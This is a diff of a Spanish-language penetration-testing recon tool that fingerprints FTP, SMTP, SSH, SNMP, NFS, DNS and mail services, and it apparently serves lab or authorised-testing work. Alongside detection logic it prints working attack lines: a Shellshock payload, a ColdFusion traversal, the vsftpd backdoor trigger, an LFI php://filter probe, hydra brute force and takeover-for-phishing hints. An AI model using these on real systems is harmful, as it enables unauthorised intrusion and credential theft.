@@ -160,7 +160,7 @@ from pathlib import Path
 
 # Versión de la herramienta. Fuente única: la usan --version, el banner y el pie
 # del informe HTML. Mantener en sincronía con CHANGELOG.md y el tag de git.
-__version__ = "2.8.1"
+__version__ = "2.9.0"
 
 # ───────────────────────── Colores ─────────────────────────
 if sys.stdout.isatty() and os.name == "posix" and not os.environ.get("NO_COLOR"):
@@ -2397,6 +2397,11 @@ def fp_ftp(ip, ports, services, host, deep):
                 _step(res, f"ftplib: login anonymous@{ip}:{port} + LIST", True, body)
                 res["findings"].append(("alta", f"FTP {port}: login anónimo permitido "
                                                 f"({len(listing)} entradas listadas)"))
+                # A#4: cruza el banner de bienvenida (ProFTPD/vsftpd/CoreFTP…) con _VERSION_CVES
+                for _hit in _banner_cves(welcome):
+                    res["findings"].append((_hit["severity"],
+                        f"FTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+                    res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
                 for ln in listing:                # botín en el listado anónimo
                     name = ln.split()[-1] if ln.split() else ""
                     if name not in (".", "..") and _SMB_LOOT_RE.search(name):
@@ -3796,6 +3801,21 @@ def fp_nfs(ip, ports, services, host, deep):
                 res["findings"].append(("alta", f"NFS export ESCRIBIBLE (rw): {share}"))
     for lbl, txt in _nse_for(services, host, ("nfs", "rpcinfo")):
         _step(res, f"nmap {lbl}", True, txt, note="exports y servicios RPC que ya enumeró nmap")
+        # A#24 nfs-ls parser: ficheros sensibles DENTRO de los exports SIN montar, + UID/GID
+        if "nfs-ls" in lbl.lower() or re.search(r"\d+\s+\d+\s+\d+\s+", txt):
+            _nfs_hits = _nfs_sensitive_files_from_ls(txt)
+            if _nfs_hits:
+                _top = _nfs_hits[:8]
+                res["findings"].append(("alta",
+                    f"NFS nfs-ls: {len(_nfs_hits)} fichero(s) sensibles SIN MONTAR — "
+                    + "; ".join(f"{h['name']} (UID={h['uid']}, {', '.join(h['reasons'])})" for h in _top)))
+                # UIDs no-triviales → recomendación "crea user local con UID X"
+                _uids = sorted({h['uid'] for h in _top if h['uid'] not in (0,)})
+                if _uids:
+                    _u0 = _uids[0]
+                    res["next"].append(
+                        f"sudo useradd -u {_u0} -m nfsreader && sudo -u nfsreader cat <fichero>   "
+                        f"# UID={_u0} es el dueño; crea un user local con ese UID y nfs mapeará permisos (no_root_squash necesario para UID=0)")
     return res
 
 
@@ -3961,6 +3981,33 @@ def fp_dns_nameservers(domains, extra_domain, dc_ip=None):
               note="SPF/DMARC/verificaciones de terceros — infraestructura de correo y proveedores externos")
         for tv in [l.strip().strip('"') for l in out2.splitlines() if l.strip() and not l.lstrip().startswith(";")]:
             res["findings"].append(("info", f"TXT {dom}: {tv}"))
+            # A#10 SPF parse: IPs internas + providers
+            if "v=spf1" in tv.lower():
+                _spf = _parse_spf_record(tv)
+                _internal = _spf_internal_ips(_spf["ip4"])
+                if _internal:
+                    res["findings"].append(("alta",
+                        f"SPF de {dom} LEAKA IPs internas (RFC1918/CGNAT) — {', '.join(_internal)} — in-scope lateral desde tu posición"))
+                    res["next"].append(
+                        f"nmap -sC -sV -p- {_internal[0].split('/')[0]}   # escanear la IP interna leaked en el SPF")
+                _provs = _txt_providers(_spf["includes"])
+                _named = [f"{inc}→{name}" for inc, name in _provs if name]
+                if _named:
+                    res["findings"].append(("info",
+                        f"SPF de {dom}: proveedores externos — {'; '.join(_named[:6])}"))
+                _unk = [inc for inc, name in _provs if not name]
+                if _unk:
+                    res["findings"].append(("info",
+                        f"SPF de {dom}: includes no mapeados (quizá infra propia) — {', '.join(_unk[:6])}"))
+        # A#20 MX classifier
+        rc3, out3 = run_capture(["dig", "MX", dom, "+short"], timeout=15)
+        _mxh = [l.split()[-1].rstrip(".").lower() for l in (out3 or "").splitlines()
+                if l.strip() and not l.lstrip().startswith(";") and l.split() and l.split()[-1]]
+        if _mxh:
+            _cls = _classify_mx(_mxh)
+            res["findings"].append(("info",
+                f"MX de {dom}: {_cls['kind']} — " + ", ".join(h for h, _ in _cls['providers'])))
+            res["next"] += _mail_stack_tips(_cls)
         any_axfr = False
         for ns in nss:
             if _dns_axfr_against(res, dom, ns, domains):
@@ -4107,6 +4154,32 @@ def fp_subdomains(domains, extra_domain):
     if found:
         res["next"].append("Confirma estos subdominios como vhost real (ya se prueban solos en la Fase 7) y añádelos a /etc/hosts")
         res["passive_subdomains"] = sorted(set(found))
+        # A#12 subdomain-takeover: resolve CNAME de cada uno + fingerprint de servicio + GET opcional.
+        _takeovers = []
+        for _sub in sorted(set(found))[:30]:   # cap: no quemar DNS en subdominios gigantes
+            _rc, _cn = run_capture(["dig", "CNAME", _sub, "+short"], timeout=8)
+            _cn_line = (_cn or "").strip().splitlines()
+            if not _cn_line:
+                continue
+            _cname = _cn_line[-1].strip().rstrip(".")
+            if not _cname or _cname == _sub:
+                continue
+            _t = _takeover_from_cname(_cname)
+            if not _t:
+                continue
+            # verificar con un GET read-only si el provider tiene firma confirmatoria
+            _st, _hd, _body = _http_get(f"http://{_sub}/", timeout=5)
+            _t2 = _takeover_from_cname(_cname, _body or "")
+            if _t2:
+                _takeovers.append({"subdomain": _sub, **_t2})
+        for _t in _takeovers:
+            _sev = "critica" if _t["status"] == "confirmado" else "alta"
+            res["findings"].append((_sev,
+                f"Subdomain takeover {_t['status']}: {_t['subdomain']} → {_t['cname']} ({_t['provider']})"
+                + (f" — evidencia: '{_t['evidence']}'" if _t['status'] == 'confirmado' else " — merece verificación manual")))
+            res["next"].append(
+                f"# subdomain takeover ({_t['provider']}): registra el bucket/app {_t['cname']} en el proveedor "
+                f"→ sirve contenido bajo {_t['subdomain']} (phishing/cookie stealing); contacta al owner ANTES")
     return res
 
 
@@ -4233,6 +4306,12 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
             vcode, vmsg = srv.verify("root")        # VRFY root
             vtxt = vmsg.decode("latin-1", "replace") if isinstance(vmsg, bytes) else str(vmsg)
             body.append(f"VRFY root → {vcode} {vtxt}")
+            # A#4: cruza el banner EHLO completo con _VERSION_CVES (OpenSMTPD/Postfix/Exim versions)
+            _ehlo_banner = "\n".join(body) + "\n" + " ".join(srv.esmtp_features or [])
+            for _hit in _banner_cves(_ehlo_banner):
+                res["findings"].append((_hit["severity"],
+                    f"SMTP {port}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+                res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
             try:
                 srv.quit()
             except smtplib.SMTPException:
@@ -4281,6 +4360,13 @@ def fp_smtp(ip, ports, services, host, deep, domains=(), extra_domain=None):
                 else:
                     res["next"].append(f"Guarda los usuarios CON @{dom} en users.txt → hydra -L users.txt -P /usr/share/wordlists/rockyou.txt -f -I {ip} pop3   # ⚠️ login POP3/IMAP = email completo (usuario@dominio)")
                 res["next"].append(f"Con la pass: nc {ip} 110 → USER <usuario>@{dom} / PASS <pass> / LIST / RETR 1   # lee el buzón (la flag va en el cuerpo)")
+                # A#6 unified identity pool: los usuarios SMTP válidos → ad_users.txt (parte local)
+                try:
+                    _base = Path(_commands_log() or ".").parent if _commands_log() else None
+                    if _base:
+                        _merge_extra_identities(str(_base), users, label=f"smtp@{ip}")
+                except (OSError, AttributeError):
+                    pass
 
     relay = False
     for lbl, txt in _nse_for(services, host, ("smtp",)):
@@ -4305,8 +4391,41 @@ def fp_imap_pop3(ip, ports, services, host, deep):
         _step(res, f"banner {ip}:{port}", bool(banner), banner or "(sin banner)")
         if port in (110, 143) and banner:
             res["findings"].append(("info", f"{port}: correo en claro (sin TLS) — credenciales viajan sin cifrar"))
+    _mail_cert_hosts, _mail_cert_emails = set(), set()
+    _mail_caps = {"login_disabled": False, "starttls": False, "auth_plain": False,
+                  "auth_login": False, "auth_cram_md5": False, "sasl": False}
     for lbl, txt in _nse_for(services, host, ("imap", "pop3", "ssl-cert")):
         _step(res, f"nmap {lbl}", True, txt, note="lo que ya sacó nmap con sus scripts NSE para este servicio")
+        # A#25 ssl-cert harvester: CN/SAN → hostname (vhost + /etc/hosts); emailAddress → identidad
+        if "ssl-cert" in lbl.lower() or "subject" in txt.lower():
+            _c = _parse_mail_ssl_cert(txt)
+            _mail_cert_hosts.update(_c["hostnames"])
+            _mail_cert_emails.update(_c["emails"])
+        if "capabilities" in lbl.lower() or "LOGINDISABLED" in txt or "STLS" in txt or "STARTTLS" in txt:
+            _caps = _parse_mail_capabilities(txt)
+            for k, v in _caps.items():
+                _mail_caps[k] = _mail_caps.get(k) or v
+    if _mail_cert_hosts:
+        res["findings"].append(("info",
+            f"Mail ssl-cert: hostnames descubiertos — {', '.join(sorted(_mail_cert_hosts)[:5])}"
+            + (" (añádelos a /etc/hosts como vhost)" if _mail_cert_hosts else "")))
+    if _mail_cert_emails:
+        res["findings"].append(("media",
+            f"Mail ssl-cert: email(s) leaked — {', '.join(sorted(_mail_cert_emails)[:5])} "
+            "(identidades directas para POP3/IMAP: el login es el EMAIL COMPLETO)"))
+        # A#6 unified identity pool: parte local de los emails → ad_users.txt
+        try:
+            _base = Path(_commands_log() or ".").parent if _commands_log() else None
+            if _base:
+                _merge_extra_identities(str(_base), list(_mail_cert_emails), label=f"mail-cert@{ip}")
+        except (OSError, AttributeError):
+            pass
+    if _mail_caps.get("auth_plain") and not _mail_caps.get("starttls"):
+        res["findings"].append(("alta",
+            f"Mail {ip}: AUTH=PLAIN SIN STARTTLS/STLS anunciado — las credenciales viajan EN CLARO (sniffables)"))
+    if _mail_caps.get("login_disabled"):
+        res["findings"].append(("info",
+            f"Mail {ip}: LOGINDISABLED anunciado en claro — para autenticar hay que negociar STLS/STARTTLS primero (o usar el puerto SSL implícito)"))
     # Next-steps según los puertos REALMENTE abiertos, no un IMAPS:993 fijo: en un host solo-POP3
     # (110/995) el 'openssl s_client -connect ip:993' apuntaba a un puerto cerrado y no daba ningún
     # comando para el POP3 que sí estaba (#41). IMAP: 993(S)/143; POP3: 995(S)/110.
@@ -4386,6 +4505,31 @@ def fp_snmp(ip, ports, services, host, deep):
         res["findings"].append(("alta", f"SNMP: community de lectura válida — '{comm}' (el árbol SNMP es accesible)"))
         _snmp_walk_juicy(res, ip, comm)    # con la community buena → walk a los OIDs jugosos
         res["next"].append(f"snmpbulkwalk -v2c -c {comm} {ip} | tee snmp.txt ; grep -iE 'pass|user|cred|key|extend|@' snmp.txt   # volcar todo y buscar secretos")
+        # A#3 SNMP loot: parse de los OIDs jugosos que _snmp_walk_juicy capturó en res["steps"]
+        _snmp_combined = "\n".join(s.get("output", "") for s in res["steps"]
+                                   if "snmpwalk" in s.get("cmd", ""))
+        _loot = _parse_snmp_loot(_snmp_combined)
+        if _loot["emails"]:
+            res["findings"].append(("media",
+                f"SNMP sysContact / email(s) leaked: {', '.join(_loot['emails'][:5])}"))
+        if _loot["users"]:
+            res["findings"].append(("alta",
+                f"SNMP LanMgr users (OID 1.3.6.1.4.1.77.1.2.25): {len(_loot['users'])} cuenta(s) — "
+                f"{', '.join(_loot['users'][:10])}" + (" …" if len(_loot['users']) > 10 else "")))
+        # A#6 unified identity pool: users + emails → ad_users.txt
+        try:
+            _base = Path(_commands_log() or ".").parent if _commands_log() else None
+            if _base and (_loot["emails"] or _loot["users"]):
+                _merge_extra_identities(str(_base), _loot["emails"] + _loot["users"],
+                                        label=f"snmp@{ip}")
+        except (OSError, AttributeError):
+            pass
+        # A#4 version→CVE: cada paquete instalado → cruce + searchsploit_one
+        for _sw in _loot["software"][:30]:
+            for _hit in _banner_cves(_sw):
+                res["findings"].append((_hit["severity"],
+                    f"SNMP software: {_sw} — {_hit['desc']} ({_hit['cve']})"))
+                res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']} para {_sw}")
     else:
         res["next"].append(f"onesixtyone -c {SNMP_WORDLIST} {ip}   # no se encontró community (prueba otra con --snmp-wordlist)")
     return res
@@ -4665,6 +4809,15 @@ def fp_ssh(ip, ports, services, host, deep):
     for lbl, txt in _nse_for(services, host, ("ssh",)):
         _step(res, f"nmap {lbl}", True, txt,
               note="algoritmos, métodos de autenticación y hostkeys que ya sacó nmap")
+    # A#4: cruza el banner SSH (OpenSSH_x.y) con _VERSION_CVES (p. ej. CVE-2018-15473 userenum).
+    for p in ports:
+        _ssh_banner = (p.get("banner") or p.get("product") or "") if isinstance(p, dict) else ""
+        if not _ssh_banner:
+            continue
+        for _hit in _banner_cves(_ssh_banner):
+            res["findings"].append((_hit["severity"],
+                f"SSH {p.get('port', '?')}: {_hit['desc']} — {_hit['cve']} (versión {_hit['version']})"))
+            res["next"].append(f"{_hit['cmd']}   # CVE {_hit['cve']}")
     # Interpola el puerto DETECTADO (SSH en 2222 y similares es muy común en labs): antes las
     # sugerencias iban fijas a :22 y el operador tenía que corregirlas a mano (#43).
     _sp = ports[0]["port"] if ports else 22
@@ -5161,6 +5314,39 @@ def _lfi_probe(base_url, script, param, host=None, timeout=8):
     return None
 
 
+def _lfi_php_rce_probe(base_url, script, param, host=None, timeout=8):
+    """A#2: Después de un LFI confirmado, UNA lectura extra: pide php.ini vía
+    php://filter/convert.base64-encode/resource=<ruta> sobre las rutas típicas y decodifica.
+    Devuelve el DICT de _parse_php_ini_flags del primer php.ini que casa, o None si ninguno.
+    Solo lectura (misma clase que /etc/passwd). _lfi_rce_plan convierte los flags en next-steps."""
+    import base64
+    import urllib.parse
+    target = urllib.parse.urljoin(base_url, script)
+    for php_path in _PHP_INI_PATHS:
+        payload = _php_filter_uri_for(php_path)
+        probe = f"{target}?{param}={urllib.parse.quote(payload, safe=':/.?&=@%')}"
+        status, _, body = _http_get(probe, host=host, timeout=timeout)
+        if status != 200 or not body:
+            continue
+        # el cuerpo entero debería ser base64 (php://filter) — decodifica tolerante
+        b64 = "".join(c for c in body if c in
+                      "ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/=\n ")
+        b64 = re.sub(r"\s+", "", b64)
+        if len(b64) < 16:
+            continue
+        try:
+            ini = base64.b64decode(b64, validate=False).decode("latin-1", "replace")
+        except (ValueError, base64.binascii.Error):
+            continue
+        # firma: php.ini real tiene secciones [PHP], o al menos 'php' en los primeros 200 bytes
+        if "[PHP]" not in ini and "php" not in ini[:200].lower():
+            continue
+        flags = _parse_php_ini_flags(ini)
+        flags["_php_ini_path"] = php_path
+        return flags
+    return None
+
+
 # Extensiones de recursos ESTÁTICOS: una URL con ?query= sobre uno de estos (p. ej. un
 # cache-buster 'app.js?v=9' o 'style.css?123') NO es un punto de inyección SQL útil, así que
 # no cuenta como candidato a SQLi GET. Lo demás (.php/.asp/.jsp/.cgi, sin extensión, APIs...) sí.
@@ -5254,15 +5440,1073 @@ def _parse_katana_jsonl(out):
             "params": sorted(set(params)), "form_details": form_details}
 
 
-def _wordlist_recos(url, forms=None, emails=None):
+# ══════════════════════════════════════════════════════════════════════════════════════════
+# Bloque de helpers PUROS 2.9.0 — tablas + funciones de análisis que convierten datos YA
+# capturados por el resto de palantir (banners, wordlist AD, salida snmpwalk, dig TXT,
+# source HTML, CNAMEs, form_details de katana, nmap NSE…) en nuevas recomendaciones y
+# señales. Todos son puros (sin red, sin subprocess) → testables en --selftest sin red
+# y reusables desde cualquier fp_*/cc_*. Nada ejecuta — solo recomienda.
+# ══════════════════════════════════════════════════════════════════════════════════════════
+
+
+# A#4 Version→CVE banner matcher — tabla curada producto+version → CVE + searchsploit + próximo paso.
+# Fuente: módulos CPTS "Latest Vulnerabilities" (11/*/02) + referencias cruzadas. Palantir YA captura
+# versiones (-sV / banners / NSE), pero no las cruzaba con una tabla. Si el banner casa un producto
+# conocido Y la versión cae en el rango vulnerable → hallazgo + comando listo para pegar.
+# Rango como función para no obligar a mantener comparadores por cada entrada.
+def _ver_tuple(s):
+    """Convierte '1.2.3-r4' → (1,2,3) truncando a 3 dígitos (lo que aporta la 4ª no suele importar
+    para cruzar un CVE). Tolerante: 'Apache/2.4.49-dev' → (2,4,49). Puro."""
+    if not s:
+        return ()
+    nums = re.findall(r"\d+", str(s))
+    return tuple(int(n) for n in nums[:3])
+
+
+def _ver_lt(v, bound):
+    """v < bound con comparación componente-a-componente, tolerando longitudes distintas
+    ((1,2) < (1,2,0) es False → se extiende con ceros). Puro."""
+    va = _ver_tuple(v); vb = _ver_tuple(bound)
+    if not va or not vb:
+        return False
+    n = max(len(va), len(vb))
+    return va + (0,) * (n - len(va)) < vb + (0,) * (n - len(vb))
+
+
+def _ver_le(v, bound):
+    va = _ver_tuple(v); vb = _ver_tuple(bound)
+    if not va or not vb:
+        return False
+    n = max(len(va), len(vb))
+    return va + (0,) * (n - len(va)) <= vb + (0,) * (n - len(vb))
+
+
+# Cada entrada: nombre canónico → (regex del producto en el banner, función version→bool, CVE,
+# severidad palantir, descripción corta, comando/pista de siguiente paso). El regex del banner
+# captura la versión en el grupo 1. Nada ejecuta — se emite como recomendación.
+_VERSION_CVES = [
+    # ProFTPD mod_copy (ya detectado en fp_ftp vía NSE, pero duplicamos aquí para banner libre)
+    ("proftpd", re.compile(r"ProFTPD\s+([\d.]+)", re.I),
+     lambda v: _ver_le(v, "1.3.5") and not _ver_lt(v, "1.3.0"),
+     "CVE-2015-3306", "critica",
+     "ProFTPD mod_copy: ejecución remota/leak SITE CPFR/CPTO (versiones ≤1.3.5)",
+     "searchsploit proftpd 1.3.5 ; msf > use exploit/unix/ftp/proftpd_modcopy_exec"),
+    # CoreFTP <727 (Case #11/03-FTP/02)
+    ("coreftp", re.compile(r"Core\s*FTP(?:\s*Server)?\s+v?([\d.]+(?:\s*build\s*\d+)?)", re.I),
+     lambda v: _ver_lt(v, "727"),   # build-number comparado como entero (truncado a 3 dígitos por _ver_tuple)
+     "CVE-2022-22836", "alta",
+     "CoreFTP Server build <727: path-traversal/RCE autenticada",
+     "searchsploit coreftp 2022"),
+    # OpenSMTPD ≤6.6.2 (mod 11/08)
+    ("opensmtpd", re.compile(r"OpenSMTPD\s+([\d.]+)", re.I),
+     lambda v: _ver_le(v, "6.6.2"),
+     "CVE-2020-7247", "critica",
+     "OpenSMTPD ≤6.6.2: inyección por MAIL FROM → RCE remoto sin autenticar",
+     "msf > use exploit/unix/smtp/opensmtpd_mailfrom ; searchsploit opensmtpd 6.6"),
+    # Microsoft RDP BlueKeep (Win7/Server 2008 R2 y anteriores)
+    ("rdp-bluekeep", re.compile(r"Windows\s+(?:Server\s+)?(2003|2008(?:\s*R2)?|7|XP)", re.I),
+     lambda _v: True,   # la rama de SO ya acota — no hay versión intra-SO que lo salve
+     "CVE-2019-0708", "critica",
+     "RDP BlueKeep (Win7/2008 R2/XP): RCE pre-auth; corre la validación oficial por NSE antes de nada",
+     "nmap -p3389 --script rdp-vuln-ms12-020,cve-2019-0708 <ip>   # NSE validador (no explota)"),
+    # SMBGhost (Windows 10 1903/1909 y Server 2004)
+    ("smbghost", re.compile(r"Windows\s+10\s+Version\s+(1903|1909|2004)", re.I),
+     lambda _v: True,
+     "CVE-2020-0796", "critica",
+     "SMBv3 SMBGhost (Win10 1903/1909/Server 2004): LPE/RCE sobre SMBv3 comprimido",
+     "nmap -p445 --script smb-vuln-cve2020-0796 <ip>   # NSE validador"),
+    # PRTG Network Monitor <18.2.39 (mod 24/04/03)
+    ("prtg", re.compile(r"PRTG(?:\s+Network\s+Monitor)?[^0-9]*(\d+\.\d+(?:\.\d+)?)", re.I),
+     lambda v: _ver_lt(v, "18.2.39"),
+     "CVE-2018-9276", "alta",
+     "PRTG <18.2.39: command injection autenticada (admin) vía notificaciones",
+     "searchsploit prtg 18 ; probar prtgadmin:prtgadmin / prtgadmin:Password123"),
+    # Adobe ColdFusion 8 (CFIDE/administrator)
+    ("coldfusion-8", re.compile(r"ColdFusion[^0-9]*(8|9|10|11)(?:\.\d+)?", re.I),
+     lambda v: _ver_tuple(v) and _ver_tuple(v)[0] in (8,),
+     "CVE-2010-2861", "alta",
+     "ColdFusion 8: lectura arbitraria de ficheros en CFIDE/administrator (sin autenticar)",
+     "curl 'http://<ip>/CFIDE/administrator/enter.cfm?locale=../../../../../ColdFusion8/lib/password.properties%00en'"),
+    # OpenSSH 7.7 user-enum (CVE-2018-15473)
+    ("openssh-userenum", re.compile(r"OpenSSH[_\s]+([\d.]+p?\d*)", re.I),
+     lambda v: _ver_lt(v, "7.8"),
+     "CVE-2018-15473", "media",
+     "OpenSSH <7.8: enumeración de usuarios por diferencia de tiempos (SSH2_MSG_USERAUTH_REQUEST)",
+     "python3 CVE-2018-15473.py -l users.txt <ip>   # o patator ssh_login user=FILE0 … 0=users.txt"),
+    # vsftpd 2.3.4 backdoor
+    ("vsftpd-234", re.compile(r"vsftpd\s+([\d.]+)", re.I),
+     lambda v: _ver_tuple(v) == (2, 3, 4),
+     "CVE-2011-2523", "critica",
+     "vsftpd 2.3.4: backdoor por smiley (:) en el USER) → shell root en 6200/tcp",
+     "msf > use exploit/unix/ftp/vsftpd_234_backdoor   # o 'USER x:)' por nc y luego nc :6200"),
+    # Shellshock (bash CGI)
+    ("shellshock", re.compile(r"Apache[^\n]*cgi|CGI/1\.\d", re.I),
+     lambda _v: True,   # banner apunta a CGI → recomendar el test; el CVE no lee versión aquí
+     "CVE-2014-6271", "alta",
+     "Shellshock: CGI con bash → RCE pre-auth (prueba header User-Agent)",
+     "curl -H 'User-Agent: () { :; }; echo; /bin/id' 'http://<ip>/cgi-bin/<script>'"),
+]
+
+
+def _banner_cves(banner):
+    """Cruza un banner (-sV / grab_banner / whatweb) con _VERSION_CVES. Devuelve lista de dicts
+    {name, cve, severity, desc, cmd} para hallazgos que casen tanto el producto como el rango de
+    versión. Puro (sin red). Caso real: un 'ProFTPD 1.3.5' en banner → una línea 'critica' +
+    el msfconsole listo, sin necesidad de que el operador cruce manualmente con un CVE DB."""
+    hits = []
+    if not banner:
+        return hits
+    for name, prod_rx, in_range, cve, sev, desc, cmd in _VERSION_CVES:
+        m = prod_rx.search(banner)
+        if not m:
+            continue
+        ver = m.group(1) if m.groups() else ""
+        try:
+            if in_range(ver):
+                hits.append({"name": name, "cve": cve, "severity": sev,
+                             "desc": desc, "cmd": cmd, "version": ver})
+        except (ValueError, TypeError):
+            continue   # tabla con un predicado que se cae con una versión rara → no bloquea el scan
+    return hits
+
+
+# A#10 SPF / TXT → IPs internas + mapeo de proveedores externos (mod 04/01).
+# Un 'v=spf1 ip4:10.129.24.8 ip4:10.72.82.106 include:spf.protection.outlook.com' leaka IPs
+# internas in-scope + delata el stack de correo (O365, Google Workspace, Mailgun, Zoho…). palantir
+# ya hace `dig TXT` (fp_dns_nameservers) pero solo imprimía los strings crudos; aquí los parsea.
+_SPF_IP4_RX = re.compile(r"\bip4:(\d{1,3}(?:\.\d{1,3}){3}(?:/\d{1,2})?)", re.I)
+_SPF_IP6_RX = re.compile(r"\bip6:([0-9A-Fa-f:]+(?:/\d{1,3})?)", re.I)
+_SPF_INCLUDE_RX = re.compile(r"\binclude:([a-z0-9_][a-z0-9._\-]*)", re.I)
+_TXT_PROVIDER_HINTS = {
+    "spf.protection.outlook.com": "Microsoft 365 / Exchange Online",
+    "_spf.google.com": "Google Workspace",
+    "amazonses.com": "Amazon SES",
+    "sendgrid.net": "SendGrid",
+    "mailgun.org": "Mailgun",
+    "spf.mandrillapp.com": "Mandrill",
+    "spf.messagingengine.com": "Fastmail",
+    "zoho.com": "Zoho Mail",
+    "pphosted.com": "Proofpoint",
+    "mimecast.com": "Mimecast",
+    "mcsv.net": "Mailchimp",
+    "spf.createsend.com": "Campaign Monitor",
+    "_spf.salesforce.com": "Salesforce",
+    "_spf.atlassian.net": "Atlassian (Jira/Confluence)",
+    "_spf.logmein.com": "LogMeIn",
+}
+
+
+def _parse_spf_record(txt_value):
+    """Extrae de un TXT con pinta de SPF ('v=spf1 …') sus mecanismos clave:
+    IPs ip4:/ip6: + includes de terceros. Devuelve dict {ip4, ip6, includes}. Puro."""
+    if not txt_value or "v=spf1" not in txt_value.lower():
+        return {"ip4": [], "ip6": [], "includes": []}
+    ip4 = sorted(dict.fromkeys(_SPF_IP4_RX.findall(txt_value)))
+    ip6 = sorted(dict.fromkeys(_SPF_IP6_RX.findall(txt_value)))
+    incs = sorted(dict.fromkeys(_SPF_INCLUDE_RX.findall(txt_value)))
+    return {"ip4": ip4, "ip6": ip6, "includes": incs}
+
+
+def _spf_internal_ips(ip4_list):
+    """De una lista de IPs/CIDRs ip4: filtra las que caen en RFC1918 (10/8, 172.16/12, 192.168/16)
+    o CGNAT (100.64/10) — esas son leaks REALES de infra interna (fuertes para in-scope lateral),
+    las demás son IPs de su propio MTA/CDN (señal más débil). Puro."""
+    out = []
+    for cidr in ip4_list or []:
+        ip = cidr.split("/", 1)[0]
+        parts = ip.split(".")
+        if len(parts) != 4:
+            continue
+        try:
+            a, b = int(parts[0]), int(parts[1])
+        except ValueError:
+            continue
+        if a == 10:
+            out.append(cidr)
+        elif a == 172 and 16 <= b <= 31:
+            out.append(cidr)
+        elif a == 192 and b == 168:
+            out.append(cidr)
+        elif a == 100 and 64 <= b <= 127:
+            out.append(cidr)
+    return out
+
+
+def _txt_providers(include_list):
+    """Mapea cada include: de un SPF a un proveedor conocido (O365/Google/Mailgun/…).
+    Devuelve lista de tuplas (include, nombre_amigable). Un include no mapeado se devuelve como
+    (include, None) — útil para destapar proveedores menos obvios. Puro."""
+    out = []
+    for inc in include_list or []:
+        low = inc.lower().rstrip(".")
+        name = None
+        for suffix, pretty in _TXT_PROVIDER_HINTS.items():
+            if low == suffix or low.endswith("." + suffix):
+                name = pretty
+                break
+        out.append((inc, name))
+    return out
+
+
+# A#11 Cloud-storage detector (passivo): cualquier referencia a S3/Azure Blob/GCS en el source
+# HTML, en una cabecera Location/Link, o en un CNAME resuelto (fp_dns/subdomains ya los tiene).
+# Bucket/host es dato — nada se descarga. Un bucket público listable → curl GET read-only (manual).
+_CLOUD_STORAGE_RX = re.compile(
+    r"\b([a-z0-9][a-z0-9.\-]{2,62})\.s3(?:[.\-][a-z0-9\-]+)?\.amazonaws\.com"
+    r"|s3-website[.\-][a-z0-9\-]+\.amazonaws\.com/([a-z0-9.\-]+)"
+    r"|\b([a-z0-9][a-z0-9.\-]{2,62})\.blob\.core\.windows\.net"
+    r"|\bstorage\.googleapis\.com/([a-z0-9.\-]+)"
+    r"|\b([a-z0-9][a-z0-9.\-]{2,62})\.storage\.googleapis\.com", re.I)
+
+
+def _cloud_storage_hits(text):
+    """Extrae buckets/blobs cloud citados en un texto (HTML, cabeceras, lista de CNAMEs…).
+    Devuelve lista de dicts {provider: 's3'|'azure'|'gcs', bucket: nombre, raw: match literal}
+    únicos y ordenados. Puro. Un bucket por línea del informe + 'curl -sI https://…' como
+    siguiente paso (read-only)."""
+    out = []
+    seen = set()
+    for m in _CLOUD_STORAGE_RX.finditer(text or ""):
+        raw = m.group(0).lower()
+        # Clasificar por sufijo + extraer bucket. El regex tiene varias ramas; cogemos el grupo
+        # que casó (el resto es None).
+        bucket = next((g for g in m.groups() if g), None) or ""
+        if "amazonaws.com" in raw:
+            prov = "s3"
+        elif "blob.core.windows.net" in raw:
+            prov = "azure"
+        elif "googleapis.com" in raw:
+            prov = "gcs"
+        else:
+            continue
+        key = (prov, bucket.lower())
+        if key in seen:
+            continue
+        seen.add(key)
+        out.append({"provider": prov, "bucket": bucket, "raw": raw})
+    return sorted(out, key=lambda d: (d["provider"], d["bucket"]))
+
+
+# A#12 Subdomain-takeover (fingerprints de can-i-take-over-xyz). Cada entrada: proveedor →
+# (suffix del CNAME que delata el servicio, substring del cuerpo HTTP que confirma "unclaimed").
+# NO probamos la toma — solo marcamos el candidato. Texto del body como substring (menor falso
+# positivo que un regex permisivo). Lista deliberadamente corta y bien cimentada.
+_TAKEOVER_FP = [
+    ("AWS S3", re.compile(r"\.s3(?:[.\-][a-z0-9\-]+)?\.amazonaws\.com\.?$", re.I),
+     "NoSuchBucket"),
+    ("GitHub Pages", re.compile(r"\.github\.io\.?$", re.I),
+     "There isn't a GitHub Pages site here"),
+    ("Heroku", re.compile(r"\.herokuapp\.com\.?$", re.I),
+     "No such app"),
+    ("Azure CloudApp", re.compile(r"\.cloudapp\.(?:net|azure\.com)\.?$", re.I),
+     "404 Web Site not found"),
+    ("Azure Blob", re.compile(r"\.blob\.core\.windows\.net\.?$", re.I),
+     "The specified bucket does not exist"),
+    ("Fastly", re.compile(r"\.fastly\.net\.?$", re.I),
+     "Fastly error: unknown domain"),
+    ("Shopify", re.compile(r"\.myshopify\.com\.?$", re.I),
+     "Sorry, this shop is currently unavailable"),
+    ("Pantheon", re.compile(r"\.pantheonsite\.io\.?$", re.I),
+     "The gods are wise, but do not know of the site which you seek"),
+    ("Tumblr", re.compile(r"\.tumblr\.com\.?$", re.I),
+     "Whatever you were looking for doesn't currently exist at this address"),
+    ("Bitbucket", re.compile(r"\.bitbucket\.io\.?$", re.I),
+     "Repository not found"),
+    ("Readme", re.compile(r"\.readme\.io\.?$", re.I),
+     "Project doesnt exist"),
+]
+
+
+def _takeover_from_cname(cname, body=""):
+    """¿El CNAME apunta a un servicio conocido Y el cuerpo HTTP trae la firma 'unclaimed'?
+    Si body='' solo se tiene el CNAME → devuelve 'candidato' (no confirmado) — merece un
+    GET manual. Si body trae la firma → devuelve 'confirmado'. None si el CNAME no casa.
+    Puro — el GET real lo hace el llamante. Para una lista grande, el llamante itera."""
+    if not cname:
+        return None
+    for provider, suffix_rx, fp_text in _TAKEOVER_FP:
+        if suffix_rx.search(cname.rstrip(".")):
+            if body and fp_text and fp_text.lower() in body.lower():
+                return {"provider": provider, "status": "confirmado",
+                        "evidence": fp_text, "cname": cname}
+            return {"provider": provider, "status": "candidato",
+                    "evidence": fp_text, "cname": cname}
+    return None
+
+
